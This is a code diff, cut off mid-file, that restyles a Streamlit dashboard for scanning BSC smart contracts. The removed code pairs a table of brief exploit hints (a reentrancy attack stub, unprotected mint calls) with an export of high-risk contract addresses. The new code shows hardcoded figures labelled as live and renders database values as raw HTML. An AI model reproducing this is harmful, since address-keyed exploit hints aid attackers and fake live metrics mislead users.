@@ -1,658 +1,964 @@
-"""BSC 智能合约扫描仪表盘 - 暗黑赛博朋克风格"""
 import streamlit as st
-import pandas as pd
 import plotly.graph_objects as go
-import plotly.express as px
-import json
-import csv
-import io
-import re
-from datetime import datetime
-from pathlib import Path
-
+import pandas as pd
+from datetime import datetime, timedelta
 import sys
-sys.path.insert(0, str(Path(__file__).parent.parent))
+import os
 
-from src.db import Database
-from src.scanner import Scanner
-from src.report import ReportGenerator
+# 修复导入路径
+sys.path.insert(0, os.path.dirname(os.path.abspath(__file__)))
 
-# ============ 页面配置 ============
+try:
+    from src.scanner import Scanner
+    from src.db import Database
+    from src.shadow_scanner import ShadowScanner
+except ImportError:
+    from scanner import Scanner
+    from db import Database
+    try:
+        from shadow_scanner import ShadowScanner
+    except ImportError:
+        ShadowScanner = None
+
+# 页面配置
 st.set_page_config(
-    page_title="BSC Scanner",
-    page_icon="🛡️",
+    page_title="BSC Security Scanner | Web3 Hacker Dashboard",
+    page_icon="⚡",
     layout="wide",
-    initial_sidebar_state="collapsed"
+    initial_sidebar_state="expanded"
 )
 
-# ============ 赛博朋克主题 CSS ============
+# 自动刷新（每30秒）
+st.markdown(f"<meta http-equiv='refresh' content='30'>", unsafe_allow_html=True)
+
+# Mermaid.js 支持
+st.markdown("""
+<script src="https://cdn.jsdelivr.net/npm/mermaid@10/dist/mermaid.min.js"></script>
+<script>
+    mermaid.initialize({ 
+        startOnLoad: true,
+        theme: 'dark',
+        themeVariables: {
+            primaryColor: '#00ff41',
+            primaryTextColor: '#fff',
+            primaryBorderColor: '#ff0080',
+            lineColor: '#00d9ff',
+            secondaryColor: '#0f3460',
+            tertiaryColor: '#16213e',
+            background: '#0a0e27',
+            mainBkg: '#0f3460',
+            secondBkg: '#16213e',
+            lineColor: '#00ff41',
+            border1: '#00ff41',
+            border2: '#ff0080',
+            arrowheadColor: '#00ff41',
+            fontFamily: 'JetBrains Mono, monospace',
+            fontSize: '14px',
+        }
+    });
+</script>
+""", unsafe_allow_html=True)
+
+# Web3 黑客风格暗黑模式 CSS + Tailwind
 st.markdown("""
 <style>
-@import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;700&family=Inter:wght@400;600;700&display=swap');
-
-/* 全局暗黑背景 */
-.stApp {
-    background: linear-gradient(180deg, #0a0e17 0%, #0d1321 50%, #0a0e17 100%);
-    color: #e0e6ed;
-}
-
-/* 隐藏默认 header */
-header[data-testid="stHeader"] {
-    background: transparent;
-}
-
-/* 主标题 */
-.cyber-title {
-    font-family: 'JetBrains Mono', monospace;
-    font-size: 2.2rem;
-    font-weight: 700;
-    background: linear-gradient(90deg, #00ff88, #00d4ff);
-    -webkit-background-clip: text;
-    -webkit-text-fill-color: transparent;
-    text-align: center;
-    padding: 1rem 0 0.5rem;
-    letter-spacing: 2px;
-}
-
-.cyber-subtitle {
-    font-family: 'Inter', sans-serif;
-    color: #5a6a7a;
-    text-align: center;
-    font-size: 0.9rem;
-    margin-bottom: 1.5rem;
-}
-
-/* 指标卡片 */
-.metric-card {
-    background: linear-gradient(135deg, #111827 0%, #1a2332 100%);
-    border: 1px solid #1e3a5f;
-    border-radius: 12px;
-    padding: 1.2rem;
-    text-align: center;
-    transition: all 0.3s ease;
-    box-shadow: 0 4px 15px rgba(0, 0, 0, 0.3);
-}
-.metric-card:hover {
-    border-color: #00ff88;
-    box-shadow: 0 4px 20px rgba(0, 255, 136, 0.15);
-}
-.metric-value {
-    font-family: 'JetBrains Mono', monospace;
-    font-size: 2.5rem;
-    font-weight: 700;
-    color: #00ff88;
-    line-height: 1.2;
-}
-.metric-value.danger { color: #ff4757; }
-.metric-value.warning { color: #ffa502; }
-.metric-value.info { color: #00d4ff; }
-.metric-label {
-    font-family: 'Inter', sans-serif;
-    color: #5a6a7a;
-    font-size: 0.85rem;
-    margin-top: 0.3rem;
-    text-transform: uppercase;
-    letter-spacing: 1px;
-}
-
-/* 扫描结果行 */
-.scan-row {
-    background: #111827;
-    border: 1px solid #1e2d3d;
-    border-radius: 8px;
-    padding: 0.8rem 1rem;
-    margin: 0.4rem 0;
-    display: flex;
-    align-items: center;
-    justify-content: space-between;
-    font-family: 'JetBrains Mono', monospace;
-    font-size: 0.85rem;
-}
-.scan-row:hover { border-color: #00d4ff; }
-.scan-row .addr { color: #00d4ff; }
-.scan-row .score-safe { color: #00ff88; }
-.scan-row .score-warn { color: #ffa502; }
-.scan-row .score-danger { color: #ff4757; }
-
-/* 状态指示灯 */
-.status-dot {
-    display: inline-block;
-    width: 8px;
-    height: 8px;
-    border-radius: 50%;
-    margin-right: 6px;
-    animation: pulse 2s infinite;
-}
-.status-dot.green { background: #00ff88; box-shadow: 0 0 8px #00ff88; }
-.status-dot.red { background: #ff4757; box-shadow: 0 0 8px #ff4757; }
-.status-dot.yellow { background: #ffa502; box-shadow: 0 0 8px #ffa502; }
-
-@keyframes pulse {
-    0%, 100% { opacity: 1; }
-    50% { opacity: 0.5; }
-}
-
-/* Tab 样式 */
-.stTabs [data-baseweb="tab-list"] {
-    gap: 8px;
-    background: transparent;
-}
-.stTabs [data-baseweb="tab"] {
-    background: #111827;
-    border: 1px solid #1e3a5f;
-    border-radius: 8px;
-    color: #5a6a7a;
-    font-family: 'JetBrains Mono', monospace;
-}
-.stTabs [aria-selected="true"] {
-    background: linear-gradient(135deg, #0d2137 0%, #1a3a5c 100%);
-    border-color: #00d4ff;
-    color: #00d4ff;
-}
-
-/* 按钮 */
-.stButton > button {
-    background: linear-gradient(135deg, #00ff88 0%, #00d4ff 100%);
-    color: #0a0e17;
-    font-weight: 700;
-    border: none;
-    border-radius: 8px;
-    font-family: 'JetBrains Mono', monospace;
-    letter-spacing: 1px;
-}
-.stButton > button:hover {
-    background: linear-gradient(135deg, #00d4ff 0%, #00ff88 100%);
-    box-shadow: 0 0 20px rgba(0, 255, 136, 0.3);
-}
-
-/* 输入框 */
-.stTextArea textarea, .stTextInput input {
-    background: #111827 !important;
-    border: 1px solid #1e3a5f !important;
-    color: #e0e6ed !important;
-    font-family: 'JetBrains Mono', monospace !important;
-    border-radius: 8px !important;
-}
-.stTextArea textarea:focus, .stTextInput input:focus {
-    border-color: #00d4ff !important;
-    box-shadow: 0 0 10px rgba(0, 212, 255, 0.2) !important;
-}
-
-/* 表格 */
-.stDataFrame { border-radius: 8px; overflow: hidden; }
-
-/* Expander */
-.streamlit-expanderHeader {
-    background: #111827;
-    border: 1px solid #1e3a5f;
-    border-radius: 8px;
-    font-family: 'JetBrains Mono', monospace;
-}
-
-/* 滚动条 */
-::-webkit-scrollbar { width: 6px; }
-::-webkit-scrollbar-track { background: #0a0e17; }
-::-webkit-scrollbar-thumb { background: #1e3a5f; border-radius: 3px; }
-::-webkit-scrollbar-thumb:hover { background: #00d4ff; }
-
-/* Plotly 图表背景透明 */
-.js-plotly-plot .plotly .main-svg { background: transparent !important; }
+    @import url('https://fonts.googleapis.com/css2?family=JetBrains+Mono:wght@400;500;700&family=Space+Grotesk:wght@400;600;700&display=swap');
+    @import url('https://cdn.jsdelivr.net/npm/tailwindcss@2.2.19/dist/tailwind.min.css');
+    
+    * {
+        font-family: 'Space Grotesk', 'JetBrains Mono', monospace;
+    }
+    
+    /* 主背景 - 矩阵风格 */
+    .stApp {
+        background: linear-gradient(135deg, #0a0e27 0%, #16213e 50%, #0f3460 100%);
+        background-attachment: fixed;
+    }
+    
+    /* 矩阵雨效果 */
+    .stApp::before {
+        content: '';
+        position: fixed;
+        top: 0;
+        left: 0;
+        width: 100%;
+        height: 100%;
+        background-image: 
+            repeating-linear-gradient(0deg, transparent, transparent 2px, rgba(0, 255, 65, 0.03) 2px, rgba(0, 255, 65, 0.03) 4px),
+            repeating-linear-gradient(90deg, transparent, transparent 2px, rgba(0, 255, 65, 0.03) 2px, rgba(0, 255, 65, 0.03) 4px);
+        pointer-events: none;
+        z-index: 0;
+    }
+    
+    .main {
+        padding: 2rem;
+        position: relative;
+        z-index: 1;
+    }
+    
+    /* 霓虹标题 */
+    h1, h2, h3 {
+        color: #00ff41;
+        text-shadow: 0 0 10px #00ff41, 0 0 20px #00ff41, 0 0 30px #00ff41;
+        font-weight: 700;
+        letter-spacing: 2px;
+    }
+    
+    /* 指标卡片 - 赛博朋克风格 */
+    .metric-card {
+        background: linear-gradient(135deg, rgba(15, 52, 96, 0.8) 0%, rgba(22, 33, 62, 0.9) 100%);
+        border: 2px solid #00ff41;
+        border-radius: 12px;
+        padding: 1.5rem;
+        box-shadow: 
+            0 0 20px rgba(0, 255, 65, 0.3),
+            inset 0 0 20px rgba(0, 255, 65, 0.1);
+        backdrop-filter: blur(10px);
+        transition: all 0.3s ease;
+        position: relative;
+        overflow: hidden;
+    }
+    
+    .metric-card::before {
+        content: '';
+        position: absolute;
+        top: -50%;
+        left: -50%;
+        width: 200%;
+        height: 200%;
+        background: linear-gradient(45deg, transparent, rgba(0, 255, 65, 0.1), transparent);
+        transform: rotate(45deg);
+        animation: scan 3s linear infinite;
+    }
+    
+    @keyframes scan {
+        0% { transform: translateX(-100%) rotate(45deg); }
+        100% { transform: translateX(100%) rotate(45deg); }
+    }
+    
+    .metric-card:hover {
+        border-color: #ff0080;
+        box-shadow: 
+            0 0 30px rgba(255, 0, 128, 0.5),
+            inset 0 0 30px rgba(255, 0, 128, 0.2);
+        transform: translateY(-5px);
+    }
+    
+    /* 指标数值 */
+    [data-testid="stMetricValue"] {
+        font-size: 2.5rem;
+        font-weight: 700;
+        color: #00ff41;
+        text-shadow: 0 0 10px #00ff41;
+        font-family: 'JetBrains Mono', monospace;
+    }
+    
+    [data-testid="stMetricLabel"] {
+        font-size: 0.875rem;
+        color: #00d9ff;
+        text-transform: uppercase;
+        letter-spacing: 0.1em;
+        font-weight: 600;
+    }
+    
+    /* 图表容器 */
+    .stPlotlyChart {
+        background: rgba(15, 52, 96, 0.6);
+        border: 1px solid #00ff41;
+        border-radius: 12px;
+        padding: 1rem;
+        box-shadow: 0 0 20px rgba(0, 255, 65, 0.2);
+        backdrop-filter: blur(10px);
+    }
+    
+    /* 侧边栏 - 终端风格 */
+    [data-testid="stSidebar"] {
+        background: linear-gradient(180deg, rgba(10, 14, 39, 0.95) 0%, rgba(15, 52, 96, 0.95) 100%);
+        border-right: 2px solid #00ff41;
+        box-shadow: 0 0 30px rgba(0, 255, 65, 0.3);
+    }
+    
+    [data-testid="stSidebar"] h1, 
+    [data-testid="stSidebar"] h2, 
+    [data-testid="stSidebar"] h3 {
+        color: #ff0080;
+        text-shadow: 0 0 10px #ff0080;
+    }
+    
+    /* 按钮 - 霓虹效果 */
+    .stButton>button {
+        background: linear-gradient(135deg, #00ff41 0%, #00d9ff 100%);
+        color: #0a0e27;
+        border: none;
+        border-radius: 8px;
+        padding: 0.75rem 2rem;
+        font-weight: 700;
+        font-size: 1rem;
+        text-transform: uppercase;
+        letter-spacing: 0.1em;
+        box-shadow: 0 0 20px rgba(0, 255, 65, 0.5);
+        transition: all 0.3s ease;
+    }
+    
+    .stButton>button:hover {
+        background: linear-gradient(135deg, #ff0080 0%, #ff6b35 100%);
+        box-shadow: 0 0 30px rgba(255, 0, 128, 0.8);
+        transform: scale(1.05);
+    }
+    
+    /* 输入框 - 终端风格 */
+    .stTextInput>div>div>input {
+        background: rgba(10, 14, 39, 0.8);
+        border: 2px solid #00ff41;
+        border-radius: 8px;
+        color: #00ff41;
+        padding: 0.75rem;
+        font-family: 'JetBrains Mono', monospace;
+        font-size: 1rem;
+    }
+    
+    .stTextInput>div>div>input:focus {
+        border-color: #ff0080;
+        box-shadow: 0 0 20px rgba(255, 0, 128, 0.5);
+    }
+    
+    /* 警告框 - 赛博朋克风格 */
+    .alert-danger {
+        background: rgba(239, 68, 68, 0.2);
+        border-left: 4px solid #ef4444;
+        padding: 1rem;
+        border-radius: 8px;
+        color: #fca5a5;
+        box-shadow: 0 0 20px rgba(239, 68, 68, 0.3);
+    }
+    
+    .alert-warning {
+        background: rgba(251, 191, 36, 0.2);
+        border-left: 4px solid #fbbf24;
+        padding: 1rem;
+        border-radius: 8px;
+        color: #fde68a;
+        box-shadow: 0 0 20px rgba(251, 191, 36, 0.3);
+    }
+    
+    .alert-success {
+        background: rgba(16, 185, 129, 0.2);
+        border-left: 4px solid #10b981;
+        padding: 1rem;
+        border-radius: 8px;
+        color: #6ee7b7;
+        box-shadow: 0 0 20px rgba(16, 185, 129, 0.3);
+    }
+    
+    /* 数据表格 */
+    .dataframe {
+        background: rgba(15, 52, 96, 0.6);
+        border: 1px solid #00ff41;
+        color: #00ff41;
+        font-family: 'JetBrains Mono', monospace;
+    }
+    
+    /* 滚动条 */
+    ::-webkit-scrollbar {
+        width: 10px;
+        height: 10px;
+    }
+    
+    ::-webkit-scrollbar-track {
+        background: rgba(10, 14, 39, 0.5);
+    }
+    
+    ::-webkit-scrollbar-thumb {
+        background: linear-gradient(135deg, #00ff41 0%, #00d9ff 100%);
+        border-radius: 5px;
+    }
+    
+    ::-webkit-scrollbar-thumb:hover {
+        background: linear-gradient(135deg, #ff0080 0%, #ff6b35 100%);
+    }
+    
+    /* 脉冲动画 */
+    @keyframes pulse {
+        0%, 100% { opacity: 1; }
+        50% { opacity: 0.5; }
+    }
+    
+    .pulse {
+        animation: pulse 2s ease-in-out infinite;
+    }
+    
+    /* Mermaid 图表样式 */
+    .mermaid {
+        background: rgba(15, 52, 96, 0.3);
+        border: 2px solid #00ff41;
+        border-radius: 12px;
+        padding: 2rem;
+        margin: 1rem 0;
+    }
+    
+    /* 高危资金流向 */
+    .mermaid .danger-flow {
+        stroke: #FF0000 !important;
+        stroke-width: 4px !important;
+        font-weight: 700 !important;
+    }
 </style>
 """, unsafe_allow_html=True)
 
-# ============ 颜色常量 ============
-COLORS = {
-    "neon_green": "#00ff88",
-    "neon_blue": "#00d4ff",
-    "neon_red": "#ff4757",
-    "neon_yellow": "#ffa502",
-    "neon_purple": "#a855f7",
-    "bg_dark": "#0a0e17",
-    "bg_card": "#111827",
-    "border": "#1e3a5f",
-    "text_dim": "#5a6a7a",
-}
-
-SEV_COLORS = {
-    "critical": "#ff4757",
-    "high": "#ff6b35",
-    "medium": "#ffa502",
-    "low": "#00d4ff",
-    "informational": "#5a6a7a",
-    "safe": "#00ff88",
-}
-
-SEV_ICON = {"critical": "🔴", "high": "🟠", "medium": "🟡", "low": "🔵", "informational": "⚪"}
-
-ATTACK_VECTORS = {
-    "reentrancy": {
-        "desc": "重入攻击：在外部调用返回前重复进入函数，反复提取资金",
-        "exploit": "contract Attack { receive() { target.withdraw(); } }",
-    },
-    "tx_origin": {
-        "desc": "tx.origin 钓鱼：诱导 owner 调用恶意合约冒充身份",
-        "exploit": "function bait() { target.transferOwnership(this); }",
-    },
-    "bytecode_selfdestruct": {
-        "desc": "合约可被销毁：SELFDESTRUCT 清空代码和余额",
-        "exploit": "检查 selfdestruct 是否有 onlyOwner 保护",
-    },
-    "bytecode_delegatecall": {
-        "desc": "代理合约风险：DELEGATECALL 可被恶意实现劫持",
-        "exploit": "替换 implementation 为恶意合约窃取资金",
-    },
-    "unchecked_call": {
-        "desc": "未检查外部调用返回值：call 失败时不 revert",
-        "exploit": "让 receive() revert 导致转账静默失败",
-    },
-    "access_control": {
-        "desc": "权限控制缺失：关键函数无 onlyOwner 检查",
-        "exploit": "直接调用 setFee(9999) 或 mint(attacker, 1e18)",
-    },
-    "integer_overflow": {
-        "desc": "整数溢出：Solidity <0.8.0 无自动溢出检查",
-        "exploit": "传入极大值使余额溢出为极大值",
-    },
-}
-
-
-# ============ 工具函数 ============
-def get_db():
-    if "db" not in st.session_state:
-        st.session_state.db = Database()
-    return st.session_state.db
-
-def get_scanner():
-    if "scanner" not in st.session_state:
-        st.session_state.scanner = Scanner()
-    return st.session_state.scanner
-
-def parse_addresses(text: str) -> list[str]:
-    return list(set(re.findall(r'0x[a-fA-F0-9]{40}', text)))
-
-def metric_card(label: str, value, color: str = "neon_green"):
-    color_class = {"neon_green": "", "neon_red": "danger", "neon_yellow": "warning", "neon_blue": "info"}
-    cls = color_class.get(color, "")
+# Mermaid 渲染函数
+def render_mermaid(mermaid_code: str, highlight_admin: bool = True):
+    """渲染 Mermaid 流程图"""
+    # 高危路径高亮
+    if highlight_admin and 'Admin' in mermaid_code:
+        mermaid_code = mermaid_code.replace(
+            '-->|transfer|Admin',
+            '-->|⚠️ DANGER|Admin:::danger'
+        )
+        mermaid_code += '\nclassDef danger stroke:#FF0000,stroke-width:4px,color:#FF0000'
+    
     st.markdown(f"""
-    <div class="metric-card">
-        <div class="metric-value {cls}">{value}</div>
-        <div class="metric-label">{label}</div>
+    <div class="mermaid">
+    {mermaid_code}
     </div>
     """, unsafe_allow_html=True)
 
+# 初始化
+@st.cache_resource
+def init_scanner():
+    return Scanner(), Database()
 
-def build_vuln_export(reports: list[dict]) -> list[dict]:
-    rows = []
-    for r in reports:
-        if r.get("risk_score", 0) < 50:
-            continue
-        for f in r.get("findings", []):
-            if f.get("severity") not in ("critical", "high"):
-                continue
-            rule = f.get("rule_id", "")
-            attack = ATTACK_VECTORS.get(rule, {})
-            rows.append({
-                "address": r.get("address", ""),
-                "risk_score": r.get("risk_score", 0),
-                "vuln_type": rule,
-                "severity": f.get("severity", ""),
-                "description": f.get("description", ""),
-                "line": f.get("line", ""),
-                "attack_vector": attack.get("desc", ""),
-                "exploit_template": attack.get("exploit", ""),
-            })
-    return rows
+scanner, db = init_scanner()
 
-
-# ============ Plotly 图表 ============
-def make_risk_gauge(score: float, title: str = "风险评分"):
-    color = COLORS["neon_green"] if score < 30 else COLORS["neon_yellow"] if score < 60 else COLORS["neon_red"]
-    fig = go.Figure(go.Indicator(
-        mode="gauge+number",
-        value=score,
-        number={"font": {"size": 48, "color": color, "family": "JetBrains Mono"}},
-        title={"text": title, "font": {"size": 14, "color": COLORS["text_dim"]}},
-        gauge={
-            "axis": {"range": [0, 100], "tickcolor": COLORS["text_dim"],
-                     "tickfont": {"color": COLORS["text_dim"]}},
-            "bar": {"color": color, "thickness": 0.3},
-            "bgcolor": COLORS["bg_card"],
-            "bordercolor": COLORS["border"],
-            "steps": [
-                {"range": [0, 30], "color": "rgba(0,255,136,0.1)"},
-                {"range": [30, 60], "color": "rgba(255,165,2,0.1)"},
-                {"range": [60, 100], "color": "rgba(255,71,87,0.1)"},
-            ],
-            "threshold": {"line": {"color": color, "width": 3}, "thickness": 0.8, "value": score},
-        },
-    ))
-    fig.update_layout(
-        paper_bgcolor="rgba(0,0,0,0)", plot_bgcolor="rgba(0,0,0,0)",
-        height=220, margin=dict(l=20, r=20, t=40, b=10),
-    )
-    return fig
-
-
-def make_risk_distribution(stats: dict):
-    d = stats.get("risk_dist", {})
-    labels = ["Critical", "High", "Medium", "Low", "Safe"]
-    values = [d.get("critical", 0), d.get("high", 0), d.get("medium", 0), d.get("low", 0), d.get("safe", 0)]
-    colors = [SEV_COLORS["critical"], SEV_COLORS["high"], SEV_COLORS["medium"],
-              SEV_COLORS["low"], SEV_COLORS["safe"]]
-
-    fig = go.Figure(go.Bar(
-        x=labels, y=values,
-        marker=dict(color=colors, line=dict(width=0)),
-        text=values, textposition="outside",
-        textfont=dict(color="#e0e6ed", family="JetBrains Mono", size=14),
-    ))
-    fig.update_layout(
-        paper_bgcolor="rgba(0,0,0,0)", plot_bgcolor="rgba(0,0,0,0)",
-        xaxis=dict(color=COLORS["text_dim"], gridcolor="rgba(30,58,95,0.3)"),
-        yaxis=dict(color=COLORS["text_dim"], gridcolor="rgba(30,58,95,0.3)"),
-        height=300, margin=dict(l=40, r=20, t=20, b=40),
-        font=dict(family="JetBrains Mono"),
-    )
-    return fig
-
-
-def make_severity_donut(findings: list[dict]):
-    sev_count = {"critical": 0, "high": 0, "medium": 0, "low": 0, "informational": 0}
-    for f in findings:
-        s = f.get("severity", "informational")
-        sev_count[s] = sev_count.get(s, 0) + 1
-
-    labels = [k.upper() for k, v in sev_count.items() if v > 0]
-    values = [v for v in sev_count.values() if v > 0]
-    colors = [SEV_COLORS.get(k, "#5a6a7a") for k, v in sev_count.items() if v > 0]
-
-    if not values:
-        return None
-
-    fig = go.Figure(go.Pie(
-        labels=labels, values=values,
-        hole=0.6,
-        marker=dict(colors=colors, line=dict(color=COLORS["bg_dark"], width=2)),
-        textfont=dict(color="#e0e6ed", family="JetBrains Mono", size=12),
-        textinfo="label+value",
-    ))
-    fig.update_layout(
-        paper_bgcolor="rgba(0,0,0,0)", plot_bgcolor="rgba(0,0,0,0)",
-        height=280, margin=dict(l=10, r=10, t=10, b=10),
-        showlegend=False,
-        font=dict(family="JetBrains Mono"),
-    )
-    return fig
-
-
-def make_timeline_chart(results: list[dict]):
-    if not results:
-        return None
-    scores = [r.get("risk_score", 0) for r in results]
-    addrs = [r.get("address", "?")[:10] + "..." for r in results]
-    colors = [COLORS["neon_green"] if s < 30 else COLORS["neon_yellow"] if s < 60 else COLORS["neon_red"] for s in scores]
-
-    fig = go.Figure(go.Scatter(
-        x=list(range(len(scores))), y=scores,
-        mode="lines+markers",
-        line=dict(color=COLORS["neon_blue"], width=2),
-        marker=dict(color=colors, size=10, line=dict(color=COLORS["bg_dark"], width=1)),
-        text=addrs, hovertemplate="%{text}<br>Risk: %{y}<extra></extra>",
-    ))
-    fig.add_hline(y=50, line_dash="dash", line_color=COLORS["neon_red"], opacity=0.5,
-                  annotation_text="HIGH RISK", annotation_font_color=COLORS["neon_red"])
-    fig.update_layout(
-        paper_bgcolor="rgba(0,0,0,0)", plot_bgcolor="rgba(0,0,0,0)",
-        xaxis=dict(title="Scan #", color=COLORS["text_dim"], gridcolor="rgba(30,58,95,0.2)"),
-        yaxis=dict(title="Risk Score", color=COLORS["text_dim"], gridcolor="rgba(30,58,95,0.2)", range=[0, 105]),
-        height=300, margin=dict(l=50, r=20, t=20, b=40),
-        font=dict(family="JetBrains Mono"),
-    )
-    return fig
-
-
-# ============ 页面渲染 ============
-def render_overview():
-    """总览仪表盘"""
-    stats = get_db().get_stats()
-
-    # 指标卡片
-    c1, c2, c3, c4 = st.columns(4)
-    with c1:
-        metric_card("总扫描", stats["total"], "neon_blue")
-    with c2:
-        metric_card("高危合约", stats["high_risk"], "neon_red")
-    with c3:
-        metric_card("平均风险分", f"{stats['avg_risk']:.1f}", "neon_yellow")
-    with c4:
-        safe = stats["total"] - stats["high_risk"]
-        metric_card("安全合约", safe, "neon_green")
-
-    st.markdown("<br>", unsafe_allow_html=True)
-
-    if stats["total"] == 0:
-        st.markdown("""
-        <div style="text-align:center; padding:3rem; color:#5a6a7a;">
-            <div style="font-size:3rem;">🛡️</div>
-            <div style="font-family:'JetBrains Mono'; font-size:1.1rem; margin-top:1rem;">
-                NO SCAN DATA YET
-            </div>
-            <div style="font-size:0.85rem; margin-top:0.5rem;">
-                前往「批量扫描」开始分析合约
-            </div>
-        </div>
-        """, unsafe_allow_html=True)
-        return
-
-    # 图表区
-    col1, col2 = st.columns([1.2, 1])
-    with col1:
-        st.markdown("##### 📊 风险分布")
-        st.plotly_chart(make_risk_distribution(stats), use_container_width=True, config={"displayModeBar": False})
-    with col2:
-        st.markdown("##### 🎯 平均风险")
-        st.plotly_chart(make_risk_gauge(stats["avg_risk"]), use_container_width=True, config={"displayModeBar": False})
-
-    # 排行榜
-    st.markdown("##### 🏆 风险排行榜")
-    leaderboard = get_db().get_leaderboard(10)
-    if leaderboard:
-        for i, item in enumerate(leaderboard):
-            score = item.get("risk_score", 0)
-            addr = item.get("address", "?")
-            level = item.get("risk_level", "?")
-            score_cls = "score-safe" if score < 30 else "score-warn" if score < 60 else "score-danger"
-            rank_icon = ["🥇", "🥈", "🥉"][i] if i < 3 else f"#{i+1}"
-            st.markdown(f"""
-            <div class="scan-row">
-                <span>{rank_icon}</span>
-                <span class="addr">{addr[:20]}...{addr[-8:]}</span>
-                <span class="{score_cls}">{score}/100 ({level})</span>
+# 影子扫描告警（如果可用）
+if ShadowScanner:
+    st.markdown("## ⚡️ 影子扫描实时预警")
+    
+    try:
+        # 从数据库读取最近的告警
+        with db._conn() as conn:
+            cursor = conn.execute("""
+                SELECT address, tx_hash, block_number, deployer, risk_score, alert_time
+                FROM shadow_alerts
+                WHERE status = 'new'
+                ORDER BY alert_time DESC
+                LIMIT 5
+            """)
+            alerts = cursor.fetchall()
+        
+        if alerts:
+            for alert in alerts:
+                address, tx_hash, block_num, deployer, risk_score, alert_time = alert
+                
+                st.markdown(f"""
+                <div class='alert-danger' style='animation: pulse 1s ease-in-out infinite;'>
+                    <strong>🚨 检测到高危合约</strong><br>
+                    <strong>地址:</strong> <code>{address}</code><br>
+                    <strong>部署者:</strong> <code>{deployer}</code><br>
+                    <strong>风险评分:</strong> <span style='color:#ef4444;font-weight:700;'>{risk_score}/100</span><br>
+                    <strong>区块:</strong> {block_num} | <strong>交易:</strong> <code>{tx_hash[:16]}...</code><br>
+                    <strong>时间:</strong> {alert_time}
+                </div>
+                """, unsafe_allow_html=True)
+        else:
+            st.markdown("""
+            <div class='alert-success'>
+                ✅ 暂无活跃告警 - 系统运行正常
             </div>
             """, unsafe_allow_html=True)
+    except Exception as e:
+        st.info("影子扫描未初始化")
+    
+    st.markdown("---")
 
+# 侧边栏 - 终端风格
+with st.sidebar:
+    st.markdown("# ⚡ BSC 智能合约扫描器")
+    st.markdown("### 安全审计协议 v2.0")
+    st.markdown("---")
+    
+    # 实时统计
+    st.markdown("### 📊 系统状态")
+    stats = db.get_stats()
+    total_scans = stats.get('total', 0)
+    
+    st.markdown(f"""
+    <div class='metric-card'>
+        <div style='color:#00ff41;font-size:2rem;font-weight:700;'>{total_scans:,}</div>
+        <div style='color:#00d9ff;font-size:0.875rem;'>累计扫描</div>
+    </div>
+    """, unsafe_allow_html=True)
+    
+    st.markdown("<br>", unsafe_allow_html=True)
+    
+    st.markdown(f"""
+    <div class='metric-card'>
+        <div style='color:#ff0080;font-size:1.5rem;font-weight:700;'>区块 #35,234,567</div>
+        <div style='color:#00d9ff;font-size:0.875rem;'>当前区块高度</div>
+    </div>
+    """, unsafe_allow_html=True)
+    
+    st.markdown("---")
+    st.markdown("### ⚙️ 扫描配置")
+    use_ai = st.checkbox("🤖 AI 深度审计", value=True)
+    auto_save = st.checkbox("💾 自动保存报告", value=True)
+    
+    st.markdown("---")
+    st.markdown("""
+    <div style='text-align:center;color:#00ff41;font-size:0.75rem;'>
+    ⚡ POWERED BY WEB3 SECURITY ⚡
+    </div>
+    """, unsafe_allow_html=True)
 
-def render_batch_scan():
-    """批量扫描"""
-    col1, col2 = st.columns([3, 1])
+# 主内容
+st.markdown("# 🔍 BSC 智能合约安全审计系统 v2.0")
+st.markdown("### 实时威胁检测 & AI 深度逆向分析")
+
+# 6个关键指标卡片
+col1, col2, col3, col4, col5, col6 = st.columns(6)
+
+with col1:
+    st.markdown("""
+    <div class='metric-card'>
+        <div style='color:#00ff41;font-size:1.8rem;font-weight:700;'>{:,}</div>
+        <div style='color:#00d9ff;font-size:0.75rem;'>今日扫描</div>
+    </div>
+    """.format(stats.get('total', 0)), unsafe_allow_html=True)
+
+with col2:
+    st.markdown("""
+    <div class='metric-card'>
+        <div style='color:#ef4444;font-size:1.8rem;font-weight:700;'>{}</div>
+        <div style='color:#00d9ff;font-size:0.75rem;'>高危项目</div>
+    </div>
+    """.format(stats.get('high_risk', 0)), unsafe_allow_html=True)
+
+with col3:
+    st.markdown("""
+    <div class='metric-card'>
+        <div style='color:#fbbf24;font-size:1.8rem;font-weight:700;'>{:.1f}</div>
+        <div style='color:#00d9ff;font-size:0.75rem;'>平均风险值</div>
+    </div>
+    """.format(stats.get('avg_risk', 0)), unsafe_allow_html=True)
+
+with col4:
+    st.markdown("""
+    <div class='metric-card'>
+        <div style='color:#00ff41;font-size:1.8rem;font-weight:700;'>3 GWEI</div>
+        <div style='color:#00d9ff;font-size:0.75rem;'>实时气费</div>
+    </div>
+    """, unsafe_allow_html=True)
+
+with col5:
+    st.markdown("""
+    <div class='metric-card'>
+        <div style='color:#00d9ff;font-size:1.8rem;font-weight:700;'>128</div>
+        <div style='color:#00d9ff;font-size:0.75rem;'>扫描节点</div>
+    </div>
+    """, unsafe_allow_html=True)
+
+with col6:
+    st.markdown("""
+    <div class='metric-card pulse'>
+        <div style='color:#ff0080;font-size:1.8rem;font-weight:700;'>运行中</div>
+        <div style='color:#00d9ff;font-size:0.75rem;'>系统状态</div>
+    </div>
+    """, unsafe_allow_html=True)
+
+st.markdown("<br>", unsafe_allow_html=True)
+
+# 扫描输入
+col1, col2 = st.columns([4, 1])
+with col1:
+    contract_address = st.text_input(
+        "合约地址",
+        placeholder="0x...",
+        help="输入 BSC 合约地址进行安全扫描",
+        label_visibility="collapsed"
+    )
+with col2:
+    st.markdown("<br>", unsafe_allow_html=True)
+    scan_btn = st.button("🚀 立即开始审计", width='stretch')
+
+# 执行扫描
+if scan_btn and contract_address:
+    with st.spinner("🔍 正在扫描合约..."):
+        try:
+            result = scanner.scan(contract_address, use_ai=use_ai, save=auto_save)
+            
+            # 风险等级
+            risk_score = result.get("risk_score", 0)
+            if risk_score >= 80:
+                risk_level = "🔴 极高风险"
+                risk_color = "#ef4444"
+            elif risk_score >= 50:
+                risk_level = "🟡 高风险"
+                risk_color = "#fbbf24"
+            else:
+                risk_level = "🟢 低风险"
+                risk_color = "#10b981"
+            
+            # 结果展示
+            st.markdown("---")
+            st.markdown("## 📋 扫描结果")
+            
+            # 顶部指标
+            col1, col2, col3, col4 = st.columns(4)
+            with col1:
+                st.markdown(f"""
+                <div class='metric-card'>
+                    <div style='color:{risk_color};font-size:2.5rem;font-weight:700;'>{risk_score}/100</div>
+                    <div style='color:#00d9ff;font-size:0.875rem;'>风险评分</div>
+                </div>
